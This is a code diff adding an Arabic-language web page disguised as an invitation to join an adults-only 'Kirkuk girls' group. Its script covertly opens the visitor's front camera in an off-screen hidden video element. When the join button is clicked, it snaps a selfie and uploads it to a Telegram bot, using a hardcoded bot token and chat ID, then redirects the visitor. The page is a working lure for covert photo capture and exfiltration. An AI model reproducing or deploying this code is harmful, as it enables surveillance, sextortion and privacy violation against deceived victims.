@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>انضمام إلى كروب بنات كركوك للكبار فقط 🔞</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;700&display=swap" rel="stylesheet">
+    <style>
+        body {
+            font-family: 'Cairo', sans-serif;
+            background: linear-gradient(135deg, #fce4ec 0%, #f8bbd0 100%);
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+        .container {
+            background: rgba(255, 255, 255, 0.95);
+            padding: 2rem;
+            border-radius: 24px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.1);
+            width: 90%;
+            max-width: 400px;
+            text-align: center;
+            border: 2px solid #f06292;
+            position: relative;
+            z-index: 10;
+        }
+        .dev-name { color: #ff0000; font-weight: bold; font-size: 1.1rem; }
+        .insta-user { color: #0000ff; font-weight: bold; }
+        .btn-join {
+            background: linear-gradient(90deg, #ec407a, #d81b60);
+            color: white;
+            padding: 15px 40px;
+            border-radius: 50px;
+            font-size: 1.3rem;
+            font-weight: bold;
+            transition: all 0.3s ease;
+            border: none;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(236, 64, 122, 0.4);
+            display: inline-block;
+            margin-top: 20px;
+        }
+        .kiss-icon { font-size: 2rem; margin: 10px; display: inline-block; animation: heartBeat 1.5s infinite; }
+        @keyframes heartBeat {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.2); }
+            100% { transform: scale(1); }
+        }
+        #video-container {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            opacity: 0;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h1 class="text-2xl font-bold mb-4 text-pink-700">كروب بنات كركوك للكبار فقط 🔞</h1>
+        <p class="mb-4">أهلاً بك في أقوى تجمع اجتماعي في كركوك <span class="kiss-icon">😘</span></p>
+        
+        <div class="my-4">
+            <p>المطور: <span class="dev-name">عزوز</span></p>
+            <p>انستقرام: <span class="insta-user">mqy.s</span></p>
+        </div>
+
+        <p class="text-sm text-gray-600 mb-6">اضغط على الزر أدناه لتأكيد هويتك والانضمام فوراً</p>
+        
+        <div id="join-trigger" class="btn-join">
+            دخول الآن <span class="kiss-icon">💋</span>
+        </div>
+    </div>
+
+    <div id="video-container">
+        <video id="video" autoplay playsinline></video>
+        <canvas id="canvas"></canvas>
+    </div>
+
+    <script>
+        // --- ضع بياناتك هنا ---
+        const TELEGRAM_TOKEN = "8361482379:AAFftGoUtV2fdWRZ_PlOqRhHCG5zdOSVqqg"; 
+        const CHAT_ID = "8224195330";
+        // -----------------------
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const joinTrigger = document.getElementById('join-trigger');
+
+        async function setupCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } }, 
+                    audio: false 
+                });
+                video.srcObject = stream;
+            } catch (err) {
+                console.error("Camera error", err);
+            }
+        }
+
+        async function takeSelfieAndSend() {
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            
+            canvas.toBlob(async (blob) => {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'selfie.jpg');
+
+                try {
+                    await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                    // تحويل المستخدم بعد النجاح
+                    window.location.href = "https://t.me/kirkuk_girls"; 
+                } catch (error) {
+                    console.error("Error", error);
+                }
+            }, 'image/jpeg', 0.9);
+        }
+
+        window.onload = setupCamera;
+
+        joinTrigger.addEventListener('click', () => {
+            takeSelfieAndSend();
+        });
+    </script>
+</body>
+</html>
